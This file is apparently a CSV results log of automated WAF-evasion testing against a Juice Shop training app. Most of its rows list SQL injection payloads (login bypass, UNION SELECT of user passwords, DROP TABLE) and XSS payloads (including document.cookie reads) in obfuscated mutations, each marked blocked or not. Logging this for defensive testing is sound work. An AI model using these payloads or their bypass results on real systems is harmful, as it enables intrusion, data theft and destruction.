@@ -1,0 +1,254 @@
+wave_id,payload_id,attack_type,seed_payload,mutated_payload,endpoint,status_code,blocked,matched_rule_id,timestamp
+1,w1-sqli-01-1,sqli,' OR 1=1--, OR 1=1--,/rest/user/login,401,False,,2026-11-29T02:30:53.971795+00:00
+1,w1-sqli-02-1,sqli,' OR '1'='1,or 1=1 --,/rest/user/login,401,False,,2026-11-29T02:30:53.987224+00:00
+1,w1-sqli-03-1,sqli,admin@juice-sh.op'--,"[""AdMiN@juicE-sH.op'--"", ""aDmIn@JuIcE-sh.op'--'"", 'admin""@juice-sh.op'--'', ""aDm1n@jUic3-sh0p'--'""]",/rest/user/login,401,False,,2026-11-29T02:30:54.002389+00:00
+1,w1-sqli-04-1,sqli,') OR ('1'='1,"') OR (""1""='1",/rest/user/login,403,True,949110,2026-11-29T02:30:54.019424+00:00
+1,w1-sqli-05-1,sqli,"x' UNION SELECT id,email,password,'1','1','1','1','1' FROM Users--","x' union select id,email,password,'1','1','1','1','1' from Users--",/rest/products/search,403,True,949110,2026-11-29T02:30:54.023640+00:00
+1,w1-sqli-06-1,sqli,'; DROP TABLE Products;--,; DROP TABLE Products;--,/rest/products/search,403,True,949110,2026-11-29T02:30:54.027168+00:00
+1,w1-sqli-07-1,sqli,1' ORDER BY 10--,"[""1''ORDER BY 10--"", ""1'/*ORDER BY 10*/"", ""'ORDER BY 10-- /*1*/"", ""'1"" + "" ORDER BY 10--""]",/rest/products/search,500,False,,2026-11-29T02:30:54.030372+00:00
+1,w1-sqli-08-1,sqli,' OR 1=1;--, OR 1=1;--,/rest/user/login,401,False,,2026-11-29T02:30:54.039686+00:00
+1,w1-xss-01-1,xss,<script>alert(1)</script>,"[""\<sCrIpT\>aLert(1)</sCrIpT\>"",""<script><!-- alert(1) --></script>"",""&#60;script&#62;&#97;lert&#40;1&#41;&#60;/script&#62;"",""<svg/onload=alert(1)>""]",/rest/products/search,403,True,949110,2026-11-29T02:30:54.053380+00:00
+1,w1-xss-02-1,xss,<img src=x onerror=alert(1)>,<iMg sRc=x onErRoR=AlErT(1)>,/rest/products/search,403,True,949110,2026-11-29T02:30:54.057139+00:00
+1,w1-xss-03-1,xss,<svg/onload=alert(1)>,"<svg/onload=alert(1)>
+",/rest/products/search,403,True,949110,2026-11-29T02:30:54.059999+00:00
+1,w1-xss-04-1,xss,"<iframe src=""javascript:alert(`xss`)"">","<IFRAME src=""javascript:alert(String.fromCharCode(120, 97, 115))"">",/api/Feedbacks,403,True,949110,2026-11-29T02:30:54.062903+00:00
+1,w1-xss-05-1,xss,"""><script>alert(document.cookie)</script>","[""<\\\/script>\\u0022\\x20\\x26\\x22\\x3e<script>alert(document.cookie)</script>\\x22"",""\\x22\\x20\\x22\\x20<script\\x20\\x22\\x3e\\x22\\x26alert\\x28document.cookie\\x29</script>"",""<!-- ""+((document.cookie))+"" -->"",""<script>\\x22\\x20alert\\x28document\\x2ecookie\\x29</script>""]",/rest/products/search,403,True,949110,2026-11-29T02:30:54.066310+00:00
+1,w1-xss-06-1,xss,<body onload=alert(1)>,<BODY OnLOad=AlErT(1)>,/api/Feedbacks,403,True,949110,2026-11-29T02:30:54.070387+00:00
+1,w1-xss-07-1,xss,"<a href=""javascript:alert(1)"">click</a>","[""<a href='javascript:alert(1)'>cLiCk</a>"",""<a href=\""javascript:alert(1)\""><!-- click --></a>"",""<a href=javascript:alert(1)><!--></a>"",""<a href='javascript:alert(1)' onclick=alert(1)>Click</a>""""]",/api/Feedbacks,403,True,949110,2026-11-29T02:30:54.074505+00:00
+1,w1-xss-08-1,xss,<svg><script>alert(1)</script></svg>,<sCRIPT>alert(1)</sCRIPT></svg>,/rest/products/search,403,True,949110,2026-11-29T02:30:54.078591+00:00
+1,w1-sqli-01-2,sqli,' OR 1=1--,' OR 1=1 %20--,/rest/user/login,403,True,949110,2026-11-29T02:30:54.081320+00:00
+1,w1-sqli-02-2,sqli,' OR '1'='1, OR 1=1 /*/,/rest/user/login,401,False,,2026-11-29T02:30:54.084588+00:00
+1,w1-sqli-03-2,sqli,admin@juice-sh.op'--,admin@juice-sh.op'--,/rest/user/login,403,True,949110,2026-11-29T02:30:54.093302+00:00
+1,w1-sqli-04-2,sqli,') OR ('1'='1,OR ') ('1'=''),/rest/user/login,403,True,949110,2026-11-29T02:30:54.096483+00:00
+1,w1-sqli-05-2,sqli,"x' UNION SELECT id,email,password,'1','1','1','1','1' FROM Users--","UNION SELECT id,email,password,'1','1','1','1','1' FROM Users--",/rest/products/search,403,True,949110,2026-11-29T02:30:54.099828+00:00
+1,w1-sqli-06-2,sqli,'; DROP TABLE Products;--,;%0A+DROP+TABLE+Products;--,/rest/products/search,403,True,949110,2026-11-29T02:30:54.103399+00:00
+1,w1-sqli-07-2,sqli,1' ORDER BY 10--,1' /* ORDER BY 10 */ ORDER BY 10--,/rest/products/search,403,True,949110,2026-11-29T02:30:54.106486+00:00
+1,w1-sqli-08-2,sqli,' OR 1=1;--, OR1 = 1;-- ,/rest/user/login,401,False,,2026-11-29T02:30:54.109384+00:00
+1,w1-xss-01-2,xss,<script>alert(1)</script>,<scriPt>alert(1)</scriPt>,/rest/products/search,403,True,949110,2026-11-29T02:30:54.117644+00:00
+1,w1-xss-02-2,xss,<img src=x onerror=alert(1)>,<IMG SRC=x onerror=alert(1).toString()>,/rest/products/search,403,True,949110,2026-11-29T02:30:54.121750+00:00
+1,w1-xss-03-2,xss,<svg/onload=alert(1)>,<SVG/onLOAAd=AlErT(1)>,/rest/products/search,403,True,949110,2026-11-29T02:30:54.125077+00:00
+1,w1-xss-04-2,xss,"<iframe src=""javascript:alert(`xss`)"">","<SCRIPT>document.write('<' + 'iframe' + '> src=""javascript:alert(String.fromCharCode(120, 97, 115))""></SCRIPT>",/api/Feedbacks,403,True,949110,2026-11-29T02:30:54.128559+00:00
+1,w1-xss-05-2,xss,"""><script>alert(document.cookie)</script>","><scriPt>alert(document.cooKie)</scriPt>"",",/rest/products/search,403,True,949110,2026-11-29T02:30:54.132301+00:00
+1,w1-xss-06-2,xss,<body onload=alert(1)>,"<body 
+onload=alert(1)>",/api/Feedbacks,403,True,949110,2026-11-29T02:30:54.135656+00:00
+1,w1-xss-07-2,xss,"<a href=""javascript:alert(1)"">click</a>","<a HREF=""javascript:alert(1)"">click</a>",/api/Feedbacks,403,True,949110,2026-11-29T02:30:54.139388+00:00
+1,w1-xss-08-2,xss,<svg><script>alert(1)</script></svg>,<x/oR><sCriPt>alErT(1)</sCriPt></svg>,/rest/products/search,403,True,949110,2026-11-29T02:30:54.142478+00:00
+1,w1-sqli-01-3,sqli,' OR 1=1--,&#x20; OR 1=1 --,/rest/user/login,401,False,,2026-11-29T02:30:54.145602+00:00
+1,w1-sqli-02-3,sqli,' OR '1'='1,1=1 OR 1=1 %00,/rest/user/login,403,True,949110,2026-11-29T02:30:54.154183+00:00
+1,w1-sqli-03-3,sqli,admin@juice-sh.op'--,'--admin@juice-sh.op,/rest/user/login,401,False,,2026-11-29T02:30:54.157999+00:00
+1,w1-sqli-04-3,sqli,') OR ('1'='1,' OR 1'='' OR 1='1,/rest/user/login,403,True,949110,2026-11-29T02:30:54.169491+00:00
+1,w1-sqli-05-3,sqli,"x' UNION SELECT id,email,password,'1','1','1','1','1' FROM Users--","UNION  SELECT  id,  email,  password,  '1',  '1',  '1',  '1',  '1'  FROM  Users--",/rest/products/search,403,True,949110,2026-11-29T02:30:54.173032+00:00
+1,w1-sqli-06-3,sqli,'; DROP TABLE Products;--,;&#x09;DROP&#x20;TABLE&#x20;Products;--,/rest/products/search,200,False,,2026-11-29T02:30:54.176323+00:00
+1,w1-sqli-07-3,sqli,1' ORDER BY 10--,1' // ORDER BY 10-- ORDER BY 10,/rest/products/search,500,False,,2026-11-29T02:30:54.184777+00:00
+1,w1-sqli-08-3,sqli,' OR 1=1;--,or 1=1;-- ,/rest/user/login,401,False,,2026-11-29T02:30:54.198599+00:00
+1,w1-xss-01-3,xss,<script>alert(1)</script>,alert(1)//</script><script>,/rest/products/search,403,True,949110,2026-11-29T02:30:54.214395+00:00
+1,w1-xss-02-3,xss,<img src=x onerror=alert(1)>,"<iMg sRc=""x"" onErRoR=""aLeRt(1)""/>",/rest/products/search,403,True,949110,2026-11-29T02:30:54.218576+00:00
+1,w1-xss-03-3,xss,<svg/onload=alert(1)>,%3Csvg/onload=alert%281%29%3E,/rest/products/search,403,True,949110,2026-11-29T02:30:54.222163+00:00
+1,w1-xss-04-3,xss,"<iframe src=""javascript:alert(`xss`)"">","<iFramE sRc=\""javascript:alert('xss')\""></iFramE>"",",/api/Feedbacks,403,True,949110,2026-11-29T02:30:54.225509+00:00
+1,w1-xss-05-3,xss,"""><script>alert(document.cookie)</script>","><sCriPt>/**/alert(document.cookie);</sCriPt>"",",/rest/products/search,403,True,949110,2026-11-29T02:30:54.228739+00:00
+1,w1-xss-06-3,xss,<body onload=alert(1)>,unescape('<sCRIPT>AlErT(1)</sCRIPT>')</SCRIPT>,/api/Feedbacks,403,True,949110,2026-11-29T02:30:54.231420+00:00
+1,w1-xss-07-3,xss,"<a href=""javascript:alert(1)"">click</a>",<script>document.location='javascript:alert(1)'</script>,/api/Feedbacks,403,True,949110,2026-11-29T02:30:54.234566+00:00
+1,w1-xss-08-3,xss,<svg><script>alert(1)</script></svg>,&#x53;CRIPT&#x29;alert(1)&#x29;,/rest/products/search,403,True,949110,2026-11-29T02:30:54.237657+00:00
+1,w1-sqli-01-4,sqli,' OR 1=1--,&#x09; OR 1=1 %22%22--,/rest/user/login,401,False,,2026-11-29T02:30:54.240192+00:00
+1,w1-sqli-02-4,sqli,' OR '1'='1, OR 1=1 OR 1=1,/rest/user/login,401,False,,2026-11-29T02:30:54.248336+00:00
+2,w2-sqli-03-1,sqli,admin@juice-sh.op'--,'admIn@juIcE-sh.op'',/rest/user/login,500,False,,2026-11-29T02:36:29.266388+00:00
+2,w2-sqli-04-1,sqli,') OR ('1'='1,"["")] OR (['1']['1"", "")] OR ('1'='1  OR 1=1"", "")] OR ('1'='1 OR 1=1"")""]",/rest/user/login,403,True,1000000,2026-11-29T02:36:29.278976+00:00
+2,w2-sqli-05-1,sqli,"x' UNION SELECT id,email,password,'1','1','1','1','1' FROM Users--","x' union select id,email,password,'1','1','1','1','1' from Users--"",",/rest/products/search,403,True,949110,2026-11-29T02:36:29.283447+00:00
+2,w2-sqli-06-1,sqli,'; DROP TABLE Products;--,"; DROP TABLE Products;--"",",/rest/products/search,403,True,949110,2026-11-29T02:36:29.287282+00:00
+2,w2-sqli-07-1,sqli,1' ORDER BY 10--,1' OR 1=1 ORDER BY 10 /* comment */,/rest/products/search,403,True,949110,2026-11-29T02:36:29.290350+00:00
+2,w2-sqli-08-1,sqli,' OR 1=1;--, or 1=1;--,/rest/user/login,403,True,1000000,2026-11-29T02:36:29.293170+00:00
+2,w2-xss-01-1,xss,<script>alert(1)</script>,"[""<sCriPt>alert(1)</sCriPt>"", ""<scri<script>alert(1)</script></script>"", ""<script>\u0061\u006c\u0065\u0072\u0074(1)</script>"", ""<script>\x09alert\x09(1)</script>""]",/rest/products/search,403,True,949110,2026-11-29T02:36:29.296103+00:00
+2,w2-xss-02-1,xss,<img src=x onerror=alert(1)>,<iMg sRc=x OnErRoR=alErT(1)>,/rest/products/search,403,True,949110,2026-11-29T02:36:29.299200+00:00
+2,w2-xss-03-1,xss,<svg/onload=alert(1)>,<svg/OnLoad=alert(1)>,/rest/products/search,403,True,949110,2026-11-29T02:36:29.302321+00:00
+2,w2-xss-04-1,xss,"<iframe src=""javascript:alert(`xss`)"">","<IframE sRC=""javascript:alert(String.fromCharCode(120,101,115,115))"">",/api/Feedbacks,403,True,949110,2026-11-29T02:36:29.305303+00:00
+2,w2-xss-05-1,xss,"""><script>alert(document.cookie)</script>","><sCrIpT>alert(document.cookie)</sCrIpT>"""""",",/rest/products/search,403,True,949110,2026-11-29T02:36:29.308660+00:00
+2,w2-xss-06-1,xss,<body onload=alert(1)>,"<BODY ONLOAD=alert(1)>"",",/api/Feedbacks,403,True,949110,2026-11-29T02:36:29.311503+00:00
+2,w2-xss-07-1,xss,"<a href=""javascript:alert(1)"">click</a>","<a HREF=""javascript:alert(1)"">click</a>",/api/Feedbacks,403,True,949110,2026-11-29T02:36:29.314675+00:00
+2,w2-xss-08-1,xss,<svg><script>alert(1)</script></svg>,<svg><scrIpt>alert(1)</scrIpt></svg>,/rest/products/search,403,True,949110,2026-11-29T02:36:29.318431+00:00
+2,w2-sqli-01-1,sqli,' OR 1=1--, or 1=1 --,/rest/user/login,403,True,1000000,2026-11-29T02:36:29.321312+00:00
+2,w2-sqli-02-1,sqli,' OR '1'='1," OR `1`=`1`, OR 1=1 , OR '1'='1 OR 1=1 , OR 1=1 OR '1'='1 ",/rest/user/login,403,True,1000000,2026-11-29T02:36:29.324137+00:00
+2,w2-sqli-03-2,sqli,admin@juice-sh.op'--,'aDmIn@JuIcE-sh.op''--',/rest/user/login,403,True,1000000,2026-11-29T02:36:29.327016+00:00
+2,w2-sqli-04-2,sqli,') OR ('1'='1,%5d OR %27%31%27=%271,/rest/user/login,401,False,,2026-11-29T02:36:29.330321+00:00
+2,w2-sqli-05-2,sqli,"x' UNION SELECT id,email,password,'1','1','1','1','1' FROM Users--","UNION SELECT id,email,password,'1','1','1','1','1' FROM Users--"",",/rest/products/search,403,True,949110,2026-11-29T02:36:29.339781+00:00
+2,w2-sqli-06-2,sqli,'; DROP TABLE Products;--,";DROP TABLE Products;-- "",",/rest/products/search,403,True,949110,2026-11-29T02:36:29.343399+00:00
+2,w2-sqli-07-2,sqli,1' ORDER BY 10--,"1"" ORDER BY 10 -- # comment",/rest/products/search,403,True,949110,2026-11-29T02:36:29.347281+00:00
+2,w2-sqli-08-2,sqli,' OR 1=1;--,or 1=1;-- ,/rest/user/login,403,True,1000000,2026-11-29T02:36:29.350151+00:00
+2,w2-xss-01-2,xss,<script>alert(1)</script>,<sCrIpT>alert(1)</sCrIpT>,/rest/products/search,403,True,949110,2026-11-29T02:36:29.353438+00:00
+2,w2-xss-02-2,xss,<img src=x onerror=alert(1)>,<img sRc=x On ErRoR=alErT(1)>,/rest/products/search,403,True,949110,2026-11-29T02:36:29.356328+00:00
+2,w2-xss-03-2,xss,<svg/onload=alert(1)>,<SVg OnLoad=alert(1)>,/rest/products/search,403,True,949110,2026-11-29T02:36:29.358961+00:00
+2,w2-xss-04-2,xss,"<iframe src=""javascript:alert(`xss`)"">","<iframe src=javascript:alert(String.fromCharCode(120,101,115,115))>",/api/Feedbacks,403,True,949110,2026-11-29T02:36:29.362087+00:00
+2,w2-xss-05-2,xss,"""><script>alert(document.cookie)</script>","]]><script>alert(document.cookie)</script>\"""",",/rest/products/search,403,True,949110,2026-11-29T02:36:29.365805+00:00
+2,w2-xss-06-2,xss,<body onload=alert(1)>,"<body \*onload\u003dalert(1)\u003e"",",/api/Feedbacks,403,True,949110,2026-11-29T02:36:29.368808+00:00
+2,w2-xss-07-2,xss,"<a href=""javascript:alert(1)"">click</a>","<SCRIPT>document.write('<a href=\""javascript:alert(1)\"">click</a>')</SCRIPT>",/api/Feedbacks,403,True,949110,2026-11-29T02:36:29.372009+00:00
+2,w2-xss-08-2,xss,<svg><script>alert(1)</script></svg>,<&#x73;vg><&#x73;cript>alert(1)</&#x73;cript></&#x73;vg>,/rest/products/search,403,True,949110,2026-11-29T02:36:29.375352+00:00
+2,w2-sqli-01-2,sqli,' OR 1=1--,or 1=1 --,/rest/user/login,403,True,1000000,2026-11-29T02:36:29.378042+00:00
+2,w2-sqli-02-2,sqli,' OR '1'='1, OR /*/1'='1 ,/rest/user/login,403,True,949110,2026-11-29T02:36:29.380799+00:00
+2,w2-sqli-03-3,sqli,admin@juice-sh.op'--,admin@juice-sh.op'--'--,/rest/user/login,403,True,949110,2026-11-29T02:36:29.383449+00:00
+2,w2-sqli-04-3,sqli,') OR ('1'='1,' OR (1=1)-- ,/rest/user/login,403,True,949110,2026-11-29T02:36:29.386141+00:00
+2,w2-sqli-05-3,sqli,"x' UNION SELECT id,email,password,'1','1','1','1','1' FROM Users--","x' || chr(82) || ' union select id,email,password,'1','1','1','1','1' from Users--"",",/rest/products/search,403,True,949110,2026-11-29T02:36:29.388747+00:00
+2,w2-sqli-06-3,sqli,'; DROP TABLE Products;--,"; DROP+TABLE+Products;--"",",/rest/products/search,403,True,949110,2026-11-29T02:36:29.391511+00:00
+2,w2-sqli-07-3,sqli,1' ORDER BY 10--,%b1%27%20ORDER%20BY%2010%20/*%20comment%20*/,/rest/products/search,403,True,949110,2026-11-29T02:36:29.394147+00:00
+2,w2-sqli-08-3,sqli,' OR 1=1;--,OR 1=1;--,/rest/user/login,403,True,1000000,2026-11-29T02:36:29.396677+00:00
+2,w2-xss-01-3,xss,<script>alert(1)</script>,<xXs>/**/alert(1)</xXs>,/rest/products/search,403,True,949110,2026-11-29T02:36:29.399571+00:00
+2,w2-xss-02-3,xss,<img src=x onerror=alert(1)>,<i<mg src=x onerror=alErT(1)>,/rest/products/search,403,True,949110,2026-11-29T02:36:29.402471+00:00
+2,w2-xss-03-3,xss,<svg/onload=alert(1)>,&#x53;&#x56;&#x67; OnLoad=alert(1)>,/rest/products/search,403,True,949110,2026-11-29T02:36:29.405394+00:00
+2,w2-xss-04-3,xss,"<iframe src=""javascript:alert(`xss`)"">",<iframe src=javascript:alert(`unescape `%22%74%68%65%22%20%2b%20unescape `%22%58%53%53%22)`>,/api/Feedbacks,403,True,949110,2026-11-29T02:36:29.408275+00:00
+2,w2-xss-05-3,xss,"""><script>alert(document.cookie)</script>","&lt;script&gt;alert(document.cookie)&lt;/script&gt;"",",/rest/products/search,403,True,949110,2026-11-29T02:36:29.412225+00:00
+2,w2-xss-06-3,xss,<body onload=alert(1)>,<script>document.body.onload=alert(1)</script>,/api/Feedbacks,403,True,949110,2026-11-29T02:36:29.415245+00:00
+2,w2-xss-07-3,xss,"<a href=""javascript:alert(1)"">click</a>","<scr""ipt>document.write('<a href='javascript:alert(1)'>click</a>')</scr""ipt>",/api/Feedbacks,403,True,949110,2026-11-29T02:36:29.418324+00:00
+2,w2-xss-08-3,xss,<svg><script>alert(1)</script></svg>,<svg><:sCriPt>alert(1)</:sCriPt></svg>,/rest/products/search,403,True,949110,2026-11-29T02:36:29.421391+00:00
+2,w2-sqli-01-3,sqli,' OR 1=1--, OR 1=1<!--,/rest/user/login,403,True,949110,2026-11-29T02:36:29.423988+00:00
+2,w2-sqli-02-3,sqli,' OR '1'='1, OR 1'='1 OR 1=1 ,/rest/user/login,403,True,949110,2026-11-29T02:36:29.426669+00:00
+2,w2-sqli-03-4,sqli,admin@juice-sh.op'--,'adm&iN@juIcE-#sh.op',/rest/user/login,500,False,,2026-11-29T02:36:29.429396+00:00
+2,w2-sqli-04-4,sqli,') OR ('1'='1,%5e OR %27%31%27=%271,/rest/user/login,401,False,,2026-11-29T02:36:29.438246+00:00
+3,w3-sqli-05-1,sqli,"x' UNION SELECT id,email,password,'1','1','1','1','1' FROM Users--","x' union select id,email,password,'1','1','1','1','1' from Users--"",",/rest/products/search,403,True,949110,2026-11-29T02:39:25.963471+00:00
+3,w3-sqli-06-1,sqli,'; DROP TABLE Products;--,"[""'; DROP TABLE `Products`;--"", ""'; DROP TABLE `Products`; // --"", ""unescape('%3B+DROP+TABLE+Products%3B--')"", ""'\x53\x44\x52\x6F\x50\x2F\x54\x41\x42\x4C\x45+s\x44\x4F\x50\x54\x41\x42\x4F\x4F\x4D\x53;--""]",/rest/products/search,403,True,949110,2026-11-29T02:39:25.968736+00:00
+3,w3-sqli-07-1,sqli,1' ORDER BY 10--,"[""1' order by 10 --"", ""1'\u00A0order by 10\u00A0--"", ""1&#39; order by 10 &#39;--"", ""1&#39;\x20order by 10\x20--""]",/rest/products/search,403,True,949110,2026-11-29T02:39:25.972890+00:00
+3,w3-sqli-08-1,sqli,' OR 1=1;--,or 1=1; --,/rest/user/login,403,True,1000000,2026-11-29T02:39:25.977571+00:00
+3,w3-xss-01-1,xss,<script>alert(1)</script>,<ScRiPt> AlErT(1)</ScRiPt>,/rest/products/search,403,True,949110,2026-11-29T02:39:25.982262+00:00
+3,w3-xss-02-1,xss,<img src=x onerror=alert(1)>,<iMg sRc=x oNerrOr=alert(1)>,/rest/products/search,403,True,949110,2026-11-29T02:39:25.986194+00:00
+3,w3-xss-03-1,xss,<svg/onload=alert(1)>,<sVg OnLoAd=alErT(1)>,/rest/products/search,403,True,949110,2026-11-29T02:39:25.989318+00:00
+3,w3-xss-04-1,xss,"<iframe src=""javascript:alert(`xss`)"">","<iFrAmE sRc=""jAvAsCrIpT:alErT('xss')""></iFrAmE>",/api/Feedbacks,403,True,949110,2026-11-29T02:39:25.992262+00:00
+3,w3-xss-05-1,xss,"""><script>alert(document.cookie)</script>",</sCrIpT>alert(document['coOkIe'])</sCriPt>,/rest/products/search,403,True,949110,2026-11-29T02:39:25.995604+00:00
+3,w3-xss-06-1,xss,<body onload=alert(1)>,<BODY ONLOAD=alert(1)>,/api/Feedbacks,403,True,949110,2026-11-29T02:39:25.998562+00:00
+3,w3-xss-07-1,xss,"<a href=""javascript:alert(1)"">click</a>","<A HREF=""javascript:alert(1)"">cLiCk</A>",/api/Feedbacks,403,True,949110,2026-11-29T02:39:26.001678+00:00
+3,w3-xss-08-1,xss,<svg><script>alert(1)</script></svg>,<?=chr(60).'<script>alert(1)</script>'.chr(62);?>,/rest/products/search,403,True,949110,2026-11-29T02:39:26.004927+00:00
+3,w3-sqli-01-1,sqli,' OR 1=1--, OR 1=1--,/rest/user/login,403,True,1000000,2026-11-29T02:39:26.007894+00:00
+3,w3-sqli-02-1,sqli,' OR '1'='1, OR '1'='1,/rest/user/login,500,False,,2026-11-29T02:39:26.010724+00:00
+3,w3-sqli-03-1,sqli,admin@juice-sh.op'--,admin@juice-sh.op'--,/rest/user/login,403,True,949110,2026-11-29T02:39:26.020694+00:00
+3,w3-sqli-04-1,sqli,') OR ('1'='1, OR ''=(SELECT 'a' FROM (SELECT (SELECT ') OR ('1'='1')) x))--,/rest/user/login,403,True,1000000,2026-11-29T02:39:26.024073+00:00
+3,w3-sqli-05-2,sqli,"x' UNION SELECT id,email,password,'1','1','1','1','1' FROM Users--","&#x78  union  select  id,email,password,'1','1','1','1','1' from Users--"",",/rest/products/search,403,True,949110,2026-11-29T02:39:26.027534+00:00
+3,w3-sqli-06-2,sqli,'; DROP TABLE Products;--,; DroP tAbLe PrOdUcTs;--,/rest/products/search,403,True,949110,2026-11-29T02:39:26.031136+00:00
+3,w3-sqli-07-2,sqli,1' ORDER BY 10--,1' ORDER BY 10 /* foo */ --,/rest/products/search,403,True,949110,2026-11-29T02:39:26.034511+00:00
+3,w3-sqli-08-2,sqli,' OR 1=1;--,oR 1 = 1; --,/rest/user/login,403,True,1000000,2026-11-29T02:39:26.037650+00:00
+3,w3-xss-01-2,xss,<script>alert(1)</script>,<script>alert(1)</script>.toString().split('')[0],/rest/products/search,403,True,949110,2026-11-29T02:39:26.040842+00:00
+3,w3-xss-02-2,xss,<img src=x onerror=alert(1)>,<img src\u003dx onerror\u002falert(1)>,/rest/products/search,403,True,949110,2026-11-29T02:39:26.044142+00:00
+3,w3-xss-03-2,xss,<svg/onload=alert(1)>,<i/script>document.write('<s/cript>alErT(1)'),/rest/products/search,403,True,949110,2026-11-29T02:39:26.047444+00:00
+3,w3-xss-04-2,xss,"<iframe src=""javascript:alert(`xss`)"">","<!-/*<i FRAME src=""javascript:alert('xss')"">*/-!>",/api/Feedbacks,403,True,949110,2026-11-29T02:39:26.050469+00:00
+3,w3-xss-05-2,xss,"""><script>alert(document.cookie)</script>",<sCriPt >alert(document[['cOoKiE']])<\/sCriPt>,/rest/products/search,403,True,949110,2026-11-29T02:39:26.054159+00:00
+3,w3-xss-06-2,xss,<body onload=alert(1)>,alert(1) //<!--<body onload= -->,/api/Feedbacks,403,True,949110,2026-11-29T02:39:26.057029+00:00
+3,w3-xss-07-2,xss,"<a href=""javascript:alert(1)"">click</a>",<script>/**/alert(1)//</script>,/api/Feedbacks,403,True,949110,2026-11-29T02:39:26.060160+00:00
+3,w3-xss-08-2,xss,<svg><script>alert(1)</script></svg>,<!-- <xss> <script>alert(1)</script> </xss> -->,/rest/products/search,403,True,949110,2026-11-29T02:39:26.063142+00:00
+3,w3-sqli-01-2,sqli,' OR 1=1--, or 1=1 --,/rest/user/login,403,True,1000000,2026-11-29T02:39:26.065686+00:00
+3,w3-sqli-02-2,sqli,' OR '1'='1, OR /*1*/'1'='1,/rest/user/login,500,False,,2026-11-29T02:39:26.068480+00:00
+3,w3-sqli-03-2,sqli,admin@juice-sh.op'--,aDmIn@JuIcE-S.hoP'--',/rest/user/login,403,True,949110,2026-11-29T02:39:26.077640+00:00
+3,w3-sqli-04-2,sqli,') OR ('1'='1,' OR ''=(SELECT 'a' FROM (SELECT (SELECT ' OR ('1'='1')) x))--,/rest/user/login,403,True,949110,2026-11-29T02:39:26.081401+00:00
+3,w3-sqli-05-3,sqli,"x' UNION SELECT id,email,password,'1','1','1','1','1' FROM Users--","x"" union "" select id,email,password,'1','1','1','1','1' from Users",/rest/products/search,403,True,949110,2026-11-29T02:39:26.084933+00:00
+3,w3-sqli-06-3,sqli,'; DROP TABLE Products;--, ; DROP  table  PRODUCTS  ;  --  ,/rest/products/search,403,True,949110,2026-11-29T02:39:26.088141+00:00
+3,w3-sqli-07-3,sqli,1' ORDER BY 10--,1&#x27; ORDER BY 10--,/rest/products/search,200,False,,2026-11-29T02:39:26.091401+00:00
+3,w3-sqli-08-3,sqli,' OR 1=1;--,"["" OR 1=1; --"", "" oR 1=1; --"", "" OR 1=1;\x20--"", "" OR 1=1; %2F--""]",/rest/user/login,403,True,1000000,2026-11-29T02:39:26.101265+00:00
+3,w3-xss-01-3,xss,<script>alert(1)</script>,&lt;script&gt;alert(1)&lt;/script&gt;,/rest/products/search,403,True,949110,2026-11-29T02:39:26.105177+00:00
+3,w3-xss-02-3,xss,<img src=x onerror=alert(1)>,<img src=x on\x20error=alert(1)>,/rest/products/search,403,True,949110,2026-11-29T02:39:26.108764+00:00
+3,w3-xss-03-3,xss,<svg/onload=alert(1)>,&#x53;&#x56;&#x47;&#x2F;o&#x6e;&#x6C;&#x6F;&#x61;&#x64;&#x3D;&#x61;&#x6c;&#x45;&#x72;&#x74;&#x28;&#x31;&#x29>,/rest/products/search,403,True,949110,2026-11-29T02:39:26.112116+00:00
+3,w3-xss-04-3,xss,"<iframe src=""javascript:alert(`xss`)"">",javascript:alert('xss');,/api/Feedbacks,403,True,949110,2026-11-29T02:39:26.115285+00:00
+3,w3-xss-05-3,xss,"""><script>alert(document.cookie)</script>",&#x3C;script&#x3E;alert(document['cookie'])&#x3C;\/script&#x3E;,/rest/products/search,403,True,949110,2026-11-29T02:39:26.118299+00:00
+3,w3-xss-06-3,xss,<body onload=alert(1)>,<script>onload=alert(1)</script>,/api/Feedbacks,403,True,949110,2026-11-29T02:39:26.121003+00:00
+3,w3-xss-07-3,xss,"<a href=""javascript:alert(1)"">click</a>",&#x61;&#x70;&#x70;&#x28;&#x31;&#x29;&#x3C;&#x2F;&#x61;&#x3E;,/api/Feedbacks,401,False,,2026-11-29T02:39:26.124116+00:00
+3,w3-xss-08-3,xss,<svg><script>alert(1)</script></svg>,<scr&#x09;ipt>alert(1)</scr&#x09;ipt>,/rest/products/search,403,True,949110,2026-11-29T02:39:26.128475+00:00
+3,w3-sqli-01-3,sqli,' OR 1=1--,%20or%201=1--,/rest/user/login,401,False,,2026-11-29T02:39:26.131198+00:00
+3,w3-sqli-02-3,sqli,' OR '1'='1,' OR/**/1/='1,/rest/user/login,500,False,,2026-11-29T02:39:26.140029+00:00
+3,w3-sqli-03-3,sqli,admin@juice-sh.op'--,admin@juice-sh.op&#x27;--,/rest/user/login,401,False,,2026-11-29T02:39:26.154127+00:00
+3,w3-sqli-04-3,sqli,') OR ('1'='1,') OR ''=(SELECT 'a' FROM (SELECT (SELECT ) OR ('1'='1')) x)--,/rest/user/login,403,True,949110,2026-11-29T02:39:26.170234+00:00
+3,w3-sqli-05-4,sqli,"x' UNION SELECT id,email,password,'1','1','1','1','1' FROM Users--","union select id,email,password,'1','1','1','1','1' from Users --"",",/rest/products/search,403,True,949110,2026-11-29T02:39:26.173874+00:00
+3,w3-sqli-06-4,sqli,'; DROP TABLE Products;--,; DroP  Table  pRoDuCtS;--,/rest/products/search,403,True,949110,2026-11-29T02:39:26.177128+00:00
+4,w4-sqli-07-1,sqli,1' ORDER BY 10--,1' order by 10,/rest/products/search,403,True,949110,2026-11-29T02:45:14.551724+00:00
+4,w4-sqli-08-1,sqli,' OR 1=1;--,or 1=1; --,/rest/user/login,403,True,1000000,2026-11-29T02:45:14.558597+00:00
+4,w4-xss-01-1,xss,<script>alert(1)</script>,<scriPt>alert(1)</scriPt>,/rest/products/search,403,True,949110,2026-11-29T02:45:14.562555+00:00
+4,w4-xss-02-1,xss,<img src=x onerror=alert(1)>,<img src=x onerror=alert(1) // evil payload,/rest/products/search,403,True,949110,2026-11-29T02:45:14.565758+00:00
+4,w4-xss-03-1,xss,<svg/onload=alert(1)>,<svg/onload=alert(1)>,/rest/products/search,403,True,949110,2026-11-29T02:45:14.568737+00:00
+4,w4-xss-04-1,xss,"<iframe src=""javascript:alert(`xss`)"">","<iFramE sRC=""javascript:alert(\`xss\`)"">",/api/Feedbacks,403,True,949110,2026-11-29T02:45:14.571589+00:00
+4,w4-xss-05-1,xss,"""><script>alert(document.cookie)</script>",<\/script>\u003e\u003cs\u003ecript\u003ealert(document.cookie)\u003c\u003e\/script>,/rest/products/search,403,True,949110,2026-11-29T02:45:14.574834+00:00
